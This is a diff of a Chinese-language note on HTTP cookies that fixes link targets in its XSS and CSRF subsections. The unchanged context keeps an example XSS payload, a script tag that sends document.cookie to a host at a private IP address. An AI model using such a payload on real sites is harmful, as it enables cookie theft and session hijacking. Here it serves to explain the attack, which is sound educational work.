@@ -178,13 +178,13 @@ func (r *Request) AddCookie(c *Cookie) {
 
 ### XSS
 
-[XSS](http security#xss)触发后盗取cookie信息，然后使用Cookie信息操作。
+[XSS](http-security#xss)触发后盗取cookie信息，然后使用Cookie信息操作。
 
 `<script>window.open('http://10.65.20.196:8080/cookie.asp?msg='+document.cookie)</script>`
 
 ### CSRF
 
-cookie是[CSRF](http csrf)两种基本触发条件之一。
+cookie是[CSRF](http-csrf)两种基本触发条件之一。
 
 [1]: https://tools.ietf.org/html/rfc6265
 [2]: https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Headers/Cookie
